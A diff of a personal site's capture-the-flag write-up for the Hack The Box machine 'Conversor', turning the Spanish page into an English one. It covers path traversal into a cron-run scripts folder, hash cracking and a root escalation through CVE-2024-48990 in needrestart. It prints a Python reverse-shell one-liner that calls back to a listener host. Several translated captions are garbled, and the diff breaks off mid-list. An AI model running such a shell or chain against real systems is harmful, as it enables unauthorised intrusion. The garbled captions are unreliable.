@@ -1,161 +1,21 @@
-<!DOCTYPE html>
-<html lang="es">
-  <head>
-    <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>Write-up - Conversor</title>
-    <link
-      rel="icon"
-      type="image/svg+xml"
-      href="../assets/icons/terminal_icon.svg"
-    />
-    <link rel="stylesheet" href="../css/styles.css" />
-    <link rel="stylesheet" href="../css/scrollbar.css" />
-    <link rel="stylesheet" href="../css/contact-modal.css" />
-    <link rel="stylesheet" href="../css/writeups.css" />
-  </head>
-  <body class="theme-locked">
-    <div class="cursor"></div>
-    <div class="cursor-glow"></div>
-
-    <!-- Sidebar -->
-    <aside class="sidebar">
-      <div class="profile">
-        <div class="profile-img">
-          <img src="../assets/images/profile.png" alt="Alan Chalco - Ne0X-Z" />
-        </div>
-        <h1>Alan Chalco - Ne0X-Z</h1>
-        <p>Software Engineer & Cybersecurity Student</p>
-      </div>
-
-      <nav>
-        <ul class="nav-menu">
-          <li>
-            <a href="../index.html">
-              <span class="nav-icon">
-                <svg viewBox="0 0 24 24">
-                  <path
-                    d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"
-                  ></path>
-                  <polyline points="9 22 9 12 15 12 15 22"></polyline>
-                </svg>
-              </span>
-              Inicio
-            </a>
-          </li>
-          <li>
-            <a href="../about.html">
-              <span class="nav-icon">
-                <svg viewBox="0 0 24 24">
-                  <circle cx="12" cy="12" r="10"></circle>
-                  <line x1="12" y1="16" x2="12" y2="12"></line>
-                  <line x1="12" y1="8" x2="12.01" y2="8"></line>
-                </svg>
-              </span>
-              Sobre Mí
-            </a>
-          </li>
-          <li>
-            <a href="../writeups/index.html" class="active">
-              <span class="nav-icon">
-                <svg viewBox="0 0 24 24">
-                  <rect
-                    x="3"
-                    y="11"
-                    width="18"
-                    height="11"
-                    rx="2"
-                    ry="2"
-                  ></rect>
-                  <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
-                </svg>
-              </span>
-              Write-ups
-            </a>
-          </li>
-          <li>
-            <a href="../blog/index.html">
-              <span class="nav-icon">
-                <svg viewBox="0 0 24 24">
-                  <path
-                    d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"
-                  ></path>
-                  <polyline points="14 2 14 8 20 8"></polyline>
-                  <line x1="16" y1="13" x2="8" y2="13"></line>
-                  <line x1="16" y1="17" x2="8" y2="17"></line>
-                  <polyline points="10 9 9 9 8 9"></polyline>
-                </svg>
-              </span>
-              Blog
-            </a>
-          </li>
-          <li>
-            <a href="#contact">
-              <span class="nav-icon">
-                <svg viewBox="0 0 24 24">
-                  <path
-                    d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"
-                  ></path>
-                  <polyline points="22,6 12,13 2,6"></polyline>
-                </svg>
-              </span>
-              Contacto
-            </a>
-          </li>
-        </ul>
-      </nav>
-
-      <div class="social-links">
-        <a href="https://github.com/Ne0X-Z" title="GitHub" class="icon">
-          <svg viewBox="0 0 24 24" aria-hidden="true">
-            <path
-              d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"
-            />
-          </svg>
-        </a>
-
-        <a
-          href="https://www.linkedin.com/in/ne0xx-18a9152a7"
-          title="LinkedIn"
-          class="icon"
-        >
-          <svg viewBox="0 0 24 24" aria-hidden="true">
-            <path
-              d="M16 8a6 6 0 0 1 6 6v7h-4v-7a2 2 0 0 0-2-2 2 2 0 0 0-2 2v7h-4v-7a6 6 0 0 1 6-6z"
-            />
-            <rect x="2" y="9" width="4" height="12" />
-            <circle cx="4" cy="4" r="2" />
-          </svg>
-        </a>
-
-        <a href="https://tryhackme.com/p/ne0X" title="TryHackMe" class="icon">
-          <img src="../assets/icons/tryhackme.svg" alt="TryHackMe" />
-        </a>
-
-        <a
-          href="https://app.hackthebox.com/profile/2067867"
-          title="Hack The Box"
-          class="icon"
-        >
-          <img src="../assets/icons/htb-icon.svg" alt="Hack The Box" />
-        </a>
-      </div>
-    </aside>
-
-    <!-- Main Content -->
-    <main class="main-content">
-      <div class="writeup-container">
-        <!-- Back Button -->
-        <a href="index.html#writeups" class="back-button">
-          <svg viewBox="0 0 24 24">
-            <line x1="19" y1="12" x2="5" y2="12"></line>
-            <polyline points="12 19 5 12 12 5"></polyline>
-          </svg>
-          Volver a Write-ups
-        </a>
-
-        <!-- Header del Write-up -->
-        <div class="writeup-header">
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Conversor - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Path traversal and privilege escalation in a Linux document converter.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
           <div class="writeup-title-container">
             <div>
               <h1 class="writeup-title">Conversor</h1>
@@ -175,7 +35,7 @@
                     <line x1="8" y1="2" x2="8" y2="6"></line>
                     <line x1="3" y1="10" x2="21" y2="10"></line>
                   </svg>
-                  <span>05 de Noviembre, 2025</span>
+                  <time datetime="2025-10-28">October 28, 2025</time>
                 </div>
 
                 <div class="meta-item">
@@ -183,7 +43,7 @@
                     <circle cx="12" cy="12" r="10"></circle>
                     <polyline points="12 6 12 12 16 14"></polyline>
                   </svg>
-                  <span>20 min lectura</span>
+                  <span>15 min read</span>
                 </div>
 
                 <div class="meta-item">
@@ -191,7 +51,7 @@
                 </div>
 
                 <div class="meta-item">
-                  <img src="../assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
                   <span>Hack The Box</span>
                 </div>
               </div>
@@ -205,828 +65,382 @@
               </div>
             </div>
 
-            <img
-              src="../assets/images/writeups/conversor/conversor.png"
-              alt="Conversor"
-              class="machine-logo"
-            />
+            <img src="assets/images/writeups/conversor/conversor.png" alt="Conversor" class="machine-logo" />
           </div>
         </div>
 
         <!-- Contenido del Write-up -->
         <div class="writeup-content">
-          <!-- Info Box -->
-          <div class="info-box">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <circle cx="12" cy="12" r="10"></circle>
-                <line x1="12" y1="16" x2="12" y2="12"></line>
-                <line x1="12" y1="8" x2="12.01" y2="8"></line>
-              </svg>
-              Información de la Máquina
-            </div>
-            <p>
-              IP: 10.10.11.92 | OS: Linux | Dificultad: Easy | Plataforma: Hack
-              The Box
-            </p>
-          </div>
-
-          <h2 id="reconocimiento">Reconocimiento</h2>
-          <p>
-            Iniciamos con un análisis de puertos TCP utilizando
-            <code>nmap</code> con el objetivo de identificar los servicios
-            expuestos en el sistema de destino.
-          </p>
+          <h2 id="reconocimiento">Reconnaissance</h2>
+          <p>Start with a TCP port scan using nmap to identify the services exposed on the target.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/1.png"
+              src="assets/images/writeups/conversor/1.png"
               alt="Nmap Scan Results"
             />
           </div>
           <div class="image-caption">
-            Imagen 1: Resultados del escaneo inicial de Nmap
+            Figure 1: Initial Nmap scan results
           </div>
 
-          <p>
-            El host presenta los puertos 80 (HTTP) y 22 (SSH) abiertos. A
-            continuación se realizará un escaneo detallado de cada servicio
-            utilizando scripts NSE de Nmap orientados a detección de versiones
-            (-sCV) y enumeración de encabezados, entre otras cosas.
-          </p>
+          <p>The host exposes 80 (HTTP) and 22 (SSH). Next we run a detailed scan with NSE scripts for version detection (-sCV), header enumeration and similar checks.</p>
 
-          <div class="code-block">
-            <div class="code-header">
-              <div class="terminal-buttons">
-                <span class="btn-red"></span>
-                <span class="btn-yellow"></span>
-                <span class="btn-green"></span>
-              </div>
-              <span class="terminal-title">bash</span>
-            </div>
-            <div class="code-content">
-              <span class="prompt">$</span>
-              nmap -sCV -p22,80 -oN targetted 10.10.11.92
-            </div>
-          </div>
+          <pre data-language="bash"><code>nmap -sCV -p22,80 -oN targetted 10.10.11.92</code></pre>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/2.png"
+              src="assets/images/writeups/conversor/2.png"
               alt="Nmap Service Scan Results"
             />
           </div>
           <div class="image-caption">
-            Imagen 2: Escaneo detallado de servicios - Se identifica un dominio
+            Figure 2: Detailed Service Scan - Identifying a Domain
           </div>
 
-          <p>
-            Del escaneo se identifica un dominio asociado al servidor web.
-            Procedemos a agregarlo al archivo <code>/etc/hosts</code> para la
-            resolución DNS local.
-          </p>
+          <p>The scan reveals a domain associated with the web server. We add it to /etc/hosts for local DNS resolution.</p>
 
-          <h2 id="enumeracion">Enumeración Web</h2>
-          <p>
-            Ejecutamos <code>whatweb</code> con la URL del objetivo para
-            identificar tecnologías y frameworks utilizados en la aplicación
-            web.
-          </p>
+          <h2 id="enumeracion">Web enumeration</h2>
+          <p>Run whatweb against the target URL to identify the technologies and frameworks used by the web application.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/3.png"
-              alt="Resultados de WhatWeb"
+              src="assets/images/writeups/conversor/3.png"
+              alt="WhatWeb results"
             />
           </div>
           <div class="image-caption">
-            Imagen 3: Identificación de tecnologías con WhatWeb
+            Figure 3: Identification of technologies with the Web
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/4.png"
-              alt="Formulario de Login"
+              src="assets/images/writeups/conversor/4.png"
+              alt="Login form"
             />
           </div>
           <div class="image-caption">
-            Imagen 4: Formulario de autenticación de la aplicación
+            Figure 4: Application authentication form
           </div>
 
-          <p>
-            Al acceder a la aplicación web, encontramos un formulario de login.
-            Probando credenciales por defecto como <code>admin:admin</code>,
-            logramos acceder exitosamente.
-          </p>
+          <p>Opening the web app gives us a login form. Trying default credentials such as admin:admin works.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/5.png"
-              alt="Panel de Administración"
+              src="assets/images/writeups/conversor/5.png"
+              alt="Admin panel"
             />
           </div>
           <div class="image-caption">
-            Imagen 5: Acceso como un usuario "admin".
+            Figure 5: Access as an &quot;admin&quot; user.
           </div>
 
-          <h2 id="analisis-codigo">Análisis del Código Fuente</h2>
+          <h2 id="analisis-codigo">Source code review</h2>
 
-          <p>
-            En la sección "About" del panel, encontramos información relevante
-            sobre la aplicación y la posibilidad de descargar el código fuente.
-          </p>
+          <p>In the About section of the panel we find information about the application and the option to download its source code.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/6.png"
-              alt="Sección About"
+              src="assets/images/writeups/conversor/6.png"
+              alt="About section"
             />
           </div>
           <div class="image-caption">
-            Imagen 6: Sección About con enlace al código fuente
+            Figure 6: Section About with link to source code
           </div>
 
-          <p>
-            Procedemos a descargar y analizar el código fuente de la aplicación
-            para identificar posibles vulnerabilidades.
-          </p>
+          <p>We download and review the source code to look for vulnerabilities.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/7.png"
-              alt="README del código"
+              src="assets/images/writeups/conversor/7.png"
+              alt="Code README"
             />
           </div>
           <div class="image-caption">
-            Imagen 7: Contenido del archivo README
+            Figure 7: Content of the file ReadME
           </div>
 
-          <p>
-            El README nos revela información crítica: el servidor tiene una
-            tarea cron que ejecuta scripts de Python en el directorio scripts/
-            en la raíz de la web como el usuario <code>www-data</code>. Si
-            logramos subir un archivo <code>.py</code> en esa ruta, podríamos
-            ejecutar código arbitrario.
-          </p>
+          <p>The README reveals something critical: the server has a cron job that runs Python scripts from the scripts/ directory at the web root as www-data. If we can upload a .py file there, we get arbitrary code execution.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/8.png"
-              alt="Análisis del código"
+              src="assets/images/writeups/conversor/8.png"
+              alt="Code review"
             />
           </div>
           <div class="image-caption">
-            Imagen 8: Análisis del código - Identificación de tarea cron
+            Figure 8: Code analysis - Cron task identification
           </div>
 
-          <h3>Identificación de Path Traversal</h3>
+          <h3>Identifying path traversal</h3>
 
-          <p>
-            Analizando el código fuente, identificamos una sección sospechosa
-            donde la aplicación convierte archivos XML a XSLT. Lo interesante es
-            que no se está validando correctamente el nombre del archivo y se lo
-            guarda directamente en el sistema. Al no existir esa validación,
-            podríamos intentar un ataque de Path Traversal.
-          </p>
+          <p>Reading the source, we find a suspicious section where the app converts XML to XSLT. The filename is not validated and is saved directly to disk. That suggests a path traversal.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/9.png"
-              alt="Código vulnerable"
+              src="assets/images/writeups/conversor/9.png"
+              alt="Vulnerable code"
             />
           </div>
           <div class="image-caption">
-            Imagen 9: Código vulnerable - Falta de validación en nombres de
-            archivo
+            Figure 9: Vulnerable code - Lack of validation in filenames
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/10.png"
-              alt="Función de subida de archivos"
+              src="assets/images/writeups/conversor/10.png"
+              alt="File upload function"
             />
           </div>
           <div class="image-caption">
-            Imagen 10: Función de procesamiento de archivos sin sanitización
+            Figure 10: File Processing Function Without Sanitization
           </div>
 
-          <p>
-            La aplicación procesa archivos XML y XSLT sin validar apropiadamente
-            el nombre del archivo. Esto sugiere la posibilidad de un ataque de
-            Path Traversal que nos permitiría escribir un archivo
-            <code>.py</code> en el directorio de scripts.
-          </p>
+          <p>The app processes XML and XSLT without validating the filename, which could let us write a .py file into the scripts directory.</p>
 
-          <h2 id="explotacion">Explotación - Path Traversal</h2>
+          <h2 id="explotacion">Path traversal</h2>
 
-          <p>
-            Procedemos a explotar la vulnerabilidad de Path Traversal para subir
-            un script Python malicioso en el directorio donde la aplicación
-            ejecuta scripts.
-          </p>
+          <p>We exploit the path traversal to upload a malicious Python script into the directory where the app runs scripts.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/11.png"
-              alt="Payload de Path Traversal"
+              src="assets/images/writeups/conversor/11.png"
+              alt="Path traversal payload"
             />
           </div>
           <div class="image-caption">
-            Imagen 11: Guardado del archivo subido sin validación del nombre.
+            Figure 11: Saved from the uploaded file without name validation.
           </div>
 
-          <div class="info-box warning">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <path
-                  d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"
-                ></path>
-                <line x1="12" y1="9" x2="12" y2="13"></line>
-                <line x1="12" y1="17" x2="12.01" y2="17"></line>
-              </svg>
-              Nota Técnica
-            </div>
-            <p>
-              El Path Traversal es una vulnerabilidad que permite acceder o
-              escribir archivos fuera del directorio permitido usando secuencias
-              como <code>../</code> para saltar carpetas y llegar a ubicaciones
-              sensibles del sistema.
-            </p>
+          <div class="note">
+
+            <p>Path traversal lets us read or write files outside the intended directory by using sequences such as ../ to walk up the filesystem.</p>
           </div>
 
-          <p>
-            Entonces, para validar si esto aplica en este caso, vamos a tratar
-            de subir un archivo que tenga un código python que nos envíe traza
-            ICMP a nuestra máquina. Si logramos ver esos paquetes en nuestra
-            máquina, sabremos que el script se ejecutó correctamente.
-          </p>
+          <p>To validate it, we upload a Python file that sends ICMP packets to our machine. If we see the packets, the script executed.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/12.png"
-              alt="Verificación de ejecución"
+              src="assets/images/writeups/conversor/12.png"
+              alt="Execution check"
             />
           </div>
           <div class="image-caption">
-            Imagen 12: Verificación de que el script se ejecuta correctamente
+            Figure 12: Verification that the script is executed correctly
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/13.png"
-              alt="Script ejecutándose"
+              src="assets/images/writeups/conversor/13.png"
+              alt="Script running"
             />
           </div>
           <div class="image-caption">
-            Imagen 13: Confirmación de ejecución del script malicioso
+            Figure 13: Confirming execution of malicious script
           </div>
 
-          <h2 id="acceso-inicial">Acceso Inicial</h2>
+          <h2 id="acceso-inicial">Initial access</h2>
 
-          <p>
-            Una vez confirmado que podemos ejecutar código Python arbitrario,
-            procedemos a modificar nuestro script para obtener una reverse
-            shell.
-          </p>
+          <p>Once arbitrary Python execution is confirmed, we modify the script to get a reverse shell.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/14.png"
+              src="assets/images/writeups/conversor/14.png"
               alt="Reverse shell payload"
             />
           </div>
           <div class="image-caption">
-            Imagen 14: Script Python con reverse shell
+            Figure 14: Script PHIPING with reverse shell
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/15.png"
-              alt="Acceso obtenido"
+              src="assets/images/writeups/conversor/15.png"
+              alt="Access obtained"
             />
           </div>
           <div class="image-caption">
-            Imagen 15: Reverse shell recibida - Acceso inicial al sistema
+            Figure 15: Reverse received shell - Initial access to system
           </div>
 
-          <div class="info-box success">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
-                <polyline points="22 4 12 14.01 9 11.01"></polyline>
-              </svg>
-              Acceso Inicial Obtenido
-            </div>
-            <p>
-              Hemos obtenido acceso al sistema como el usuario de la aplicación
-              web.
-            </p>
+          <div class="note">
+
+            <p>We land on the system as the web application user.</p>
           </div>
 
-          <h3>Enumeración Post-Explotación</h3>
+          <h3>Post-exploitation enumeration</h3>
 
-          <p>
-            Durante la enumeración del sistema encontramos la base de datos que
-            usa aplicación web. Y dentro de la misma encontramos las contraseñas
-            encriptadas de los usuarios.
-          </p>
+          <p>While enumerating the host we find the application database, which contains encrypted user passwords.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/16.png"
-              alt="Base de datos"
+              src="assets/images/writeups/conversor/16.png"
+              alt="Database"
             />
           </div>
           <div class="image-caption">
-            Imagen 16: Credenciales encontradas en la base de datos
+            Figure 16: Credentials found in the database
           </div>
 
-          <p>
-            Hay un usuario llamado <code>Fismathack</code> el cuál también
-            existe como usuario del sistema. Su credencial encontrada en la base
-            de datos podrían ser reutilizadas en el sistema, por lo que podemos
-            tratar de crackear el hash.
-          </p>
+          <p>There is a user called Fismathack who also exists as a system user. The credential from the database may be reused on the host, so we try to crack the hash.</p>
 
           <div class="writeup-image">
-            <img src="../assets/images/writeups/conversor/17.png" />
+            <img loading="lazy" src="assets/images/writeups/conversor/17.png" />
           </div>
           <div class="image-caption">
-            Imagen 17: Crackeando hashes con la herramienta CrackStation.
+            Figure 17: Cracking Hashes with the CrackSOT tool.
           </div>
 
-          <p>Vemos que sí hemos logrado crackear el hash.</p>
+          <p>The hash cracks.</p>
 
           <div class="writeup-image">
-            <img src="../assets/images/writeups/conversor/18.png" />
+            <img loading="lazy" src="assets/images/writeups/conversor/18.png" />
           </div>
           <div class="image-caption">
-            Imagen 18: Escalando a usuario Fismathack.
+            Figure 18: Climbing to Fismathack user.
           </div>
 
-          <div class="info-box success">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
-                <polyline points="22 4 12 14.01 9 11.01"></polyline>
-              </svg>
-              User Flag Obtenida
-            </div>
-            <p>
-              Las credenciales fueron válidas y obtuvimos acceso como el usuario
-              <code>Fismathack</code>.
-            </p>
+          <div class="note">
+
+            <p>The credentials are valid and we log in as Fismathack.</p>
           </div>
 
-          <h2 id="escalada">Escalada de Privilegios</h2>
+          <h2 id="escalada">Privilege escalation</h2>
 
-          <p>
-            Ejecutamos <code>sudo -l</code> para verificar los comandos que el
-            usuario actual puede ejecutar con privilegios de sudoers.
-          </p>
+          <p>We run sudo -l to see what the current user can execute with sudoers privileges.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/19.png"
-              alt="Permisos sudo"
+              src="assets/images/writeups/conversor/19.png"
+              alt="Sudo privileges"
             />
           </div>
           <div class="image-caption">
-            Imagen 19: Usuario puede ejecutar needrestart como root
+            Figure 19: User can run the key to the root
           </div>
 
-          <p>
-            El usuario puede ejecutar <code>/usr/bin/needrestart</code> como
-            root sin contraseña.
-          </p>
+          <p>The user can run /usr/bin/needrestart as root without a password.</p>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/20.png"
-              alt="Vulnerabilidad needrestart"
+              src="assets/images/writeups/conversor/20.png"
+              alt="needrestart vulnerability"
             />
           </div>
           <div class="image-caption">
-            Imagen 20: Información sobre el binario needrestart
+            Figure 20: Information about the binaries
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/22.png"
-              alt="Análisis del exploit"
+              src="assets/images/writeups/conversor/22.png"
+              alt="Exploit analysis"
             />
           </div>
           <div class="image-caption">
-            Imagen 22: Análisis del exploit - Limitaciones del sistema
+            Figure 22: Analysis of the exploit - System limitations
           </div>
 
-          <p>
-            Investigando este binario, encontramos que existe una vulnerabilidad
-            conocida (CVE) que permite escalada de privilegios.
-          </p>
+          <p>Researching the binary, there is a known CVE that allows privilege escalation.</p>
 
-          <h3>Análisis de la Vulnerabilidad CVE-2024-48990</h3>
+          <h3>Vulnerability Analysis CVE-2024-48990</h3>
 
-          <p>
-            La vulnerabilidad radica en cómo <code>needrestart</code> determina
-            si un proceso de Python necesita reiniciarse. El programa extrae la
-            variable de entorno <code>PYTHONPATH</code> desde
-            <code>/proc/pid/environ</code> y la establece antes de ejecutar
-            Python.
-          </p>
+          <p>The flaw is in how needrestart decides whether a Python process needs a restart. It reads PYTHONPATH from /proc/pid/environ and sets it before invoking Python.</p>
 
-          <p>
-            Si un proceso de Python pertenece a un atacante local, needrestart
-            ejecuta Python con una variable <code>PYTHONPATH</code> controlada
-            por el atacante, lo que permite ejecutar código arbitrario como root
-            mediante la carga de módulos maliciosos.
-          </p>
+          <p>If a Python process belongs to a local attacker, needrestart runs Python with an attacker-controlled PYTHONPATH, which allows arbitrary code execution as root by loading malicious modules.</p>
 
-          <div class="info-box warning">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <path
-                  d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"
-                ></path>
-                <line x1="12" y1="9" x2="12" y2="13"></line>
-                <line x1="12" y1="17" x2="12.01" y2="17"></line>
-              </svg>
-              Desafío Técnico
-            </div>
-            <p>
-              Encontramos este PoC, pero el sistema objetivo no tiene
-              <code>gcc</code> instalado, lo que dificulta la compilación de
-              exploits que requieren librerías compartidas. Debemos buscar un
-              enfoque alternativo.
-            </p>
+          <div class="note">
+
+            <p>We found a PoC, but the target has no gcc installed, which makes compiling exploits that need shared libraries harder. We need another approach.</p>
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/23.png"
-              alt="Exploit alternativo"
+              src="assets/images/writeups/conversor/23.png"
+              alt="Alternative exploit"
             />
           </div>
           <div class="image-caption">
-            Imagen 23: Exploit que requiere compilación
+            Figure 23: Breit requiring compilation
           </div>
 
-          <h3>Explotación de needrestart</h3>
+          <h3>needrestart</h3>
 
-          <p>
-            Encontramos un PoC que nos explica cómo explotarlo de manera manual.
-            El ataque se basa en los siguientes pasos:
-          </p>
+          <p>We found a PoC that explains the manual exploitation. The attack has these steps:</p>
 
-          <div class="info-box">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <circle cx="12" cy="12" r="10"></circle>
-                <line x1="12" y1="16" x2="12" y2="12"></line>
-                <line x1="12" y1="8" x2="12.01" y2="8"></line>
-              </svg>
-              Pasos del Exploit
-            </div>
+          <div class="note">
+
             <ul>
-              <li>
-                Crear un módulo Python malicioso (<code>importlib</code>) con
-                código de reverse shell
-              </li>
-              <li>Iniciar un proceso Python en bucle para mantenerlo activo</li>
-              <li>
-                Exportar la variable <code>PYTHONPATH</code> apuntando a nuestro
-                módulo malicioso
-              </li>
-              <li>Ejecutar <code>needrestart</code> como root</li>
-              <li>
-                needrestart cargará nuestro módulo malicioso y ejecutará el
-                código como root
-              </li>
+              <li>Create a malicious Python module (importlib) with reverse-shell code</li>
+              <li>Start a Python process in a loop to keep it alive</li>
+              <li>Export PYTHONPATH pointing at our malicious module</li>
+              <li>Run needrestart as root</li>
+              <li>needrestart loads our malicious module and runs the code as root</li>
             </ul>
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/24.png"
-              alt="Preparación del exploit"
+              src="assets/images/writeups/conversor/24.png"
+              alt="Exploit setup"
             />
           </div>
           <div class="image-caption">
-            Imagen 24: Creación del módulo malicioso
+            Figure 24: Creating the malicious module
           </div>
 
-          <div
-            class="code-block"
-            style="
-              width: 100% !important;
-              max-width: 100% !important;
-              box-sizing: border-box;
-            "
-          >
-            <div class="code-header">
-              <div class="terminal-buttons">
-                <span class="btn-red"></span>
-                <span class="btn-yellow"></span>
-                <span class="btn-green"></span>
-              </div>
-              <span class="terminal-title">bash</span>
-            </div>
-            <div
-              class="code-content"
-              style="
-                overflow-x: auto;
-                white-space: nowrap;
-                scrollbar-width: none;
-                -ms-overflow-style: none;
-                -webkit-scrollbar: none;
-              "
-            >
-              <span class="prompt">$</span>
-              echo 'import
+          <pre data-language="bash"><code>echo 'import
               os,pty,socket;s=socket.socket();s.connect(("10.10.15.27",1337));[os.dup2(s.fileno(),f)for
-              f in(0,1,2)];pty.spawn("sh")' >> importlib/__init__.py
-            </div>
-          </div>
+              f in(0,1,2)];pty.spawn("sh")' >> importlib/__init__.py</code></pre>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/25.png"
-              alt="Exportar PYTHONPATH"
+              src="assets/images/writeups/conversor/25.png"
+              alt="Exporting PYTHONPATH"
             />
           </div>
-          <div class="image-caption">Imagen 25: main.py</div>
+          <div class="image-caption">Figure 25: main.py</div>
 
-          Ahora, creamos un archivo main.py con este contenido para que simule
-          un proceso de python en bucle Ahora, debemos exportar la variable
-          PYTHONPATH apuntando al módulo malicioso que creamos anteriormente.
+          Now, we create a main.py file with this content to simulate a looped Python process.Now, we must export the PYThonPath variable by pointing to the malicious module we created earlier.
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/26.png"
-              alt="Ejecutar needrestart"
+              src="assets/images/writeups/conversor/26.png"
+              alt="Running needrestart"
             />
           </div>
 
           <div class="image-caption">
-            Imagen 26: Exportamos variable PYTHONPATH apuntando al módulo
-            malicioso.
+            Figure 26: We export variable PYThonPath pointing to the malicious module.
           </div>
 
-          <p>
-            Después de crear el módulo malicioso y exportar la variable
-            <code>PYTHONPATH</code>, en una terminal ejecutamos el script
-            main.py y nos ponemos en escucha en nuestra máquina atacante.
-          </p>
+          <p>After creating the module and exporting PYTHONPATH, run main.py in one terminal and start a listener on our machine.</p>
 
-          <p>
-            Finalmente, en otra terminal ejecutamos
-            <code>sudo /usr/bin/needrestart</code> para activar la
-            vulnerabilidad y obtener una shell root.
-          </p>
+          <p>Finally, in another terminal run sudo /usr/bin/needrestart to trigger the vulnerability and get a root shell.</p>
 
-          <div class="info-box warning">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <path
-                  d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"
-                ></path>
-                <line x1="12" y1="9" x2="12" y2="13"></line>
-                <line x1="12" y1="17" x2="12.01" y2="17"></line>
-              </svg>
-              Nota Importante
-            </div>
-            <p>
-              La primera vez que ejecutemos <code>main.py</code>,
-              recibiremos una reverse shell como nuestro usuario actual (no como
-              root). Simplemente cerramos esa shell con Ctrl+C y ejecutamos
-              <code>needrestart</code>
-              como root. Lo importante es que el script <code>main.py</code> continúe
-              ejecutándose en segundo plano.
-            </p>
+          <div class="note">
+
+            <p>The first time main.py runs we get a shell as our current user, not root. We close that shell with Ctrl+C and run needrestart as root. The important part is to keep main.py running in the background.</p>
           </div>
 
           <div class="writeup-image">
             <img
-              src="../assets/images/writeups/conversor/27.png"
-              alt="Root shell obtenida"
+              src="assets/images/writeups/conversor/27.png"
+              alt="Root shell obtained"
             />
           </div>
           <div class="image-caption">
-            Imagen 27: Root shell obtenida exitosamente
+            Figure 27: Successfully Achieved Root shell
           </div>
 
-          <div class="info-box success">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
-                <polyline points="22 4 12 14.01 9 11.01"></polyline>
-              </svg>
-              Root Flag Obtenida
-            </div>
-            <p>
-              Hemos obtenido acceso root al sistema explotando la vulnerabilidad
-              CVE-2024-48990 en needrestart.
-            </p>
+          <div class="note">
+
+            <p>We get root by exploiting CVE-2024-48990 in needrestart.</p>
           </div>
 
-          <h3>Resumen del Ataque</h3>
-
-          <p>La cadena de explotación completa fue la siguiente:</p>
-
-          <div class="info-box">
-            <div class="info-box-title">
-              <svg viewBox="0 0 24 24">
-                <polyline points="22 12 18 12 15 21 9 3 6 12 2 12"></polyline>
-              </svg>
-              Cadena de Ataque
-            </div>
-            <ul>
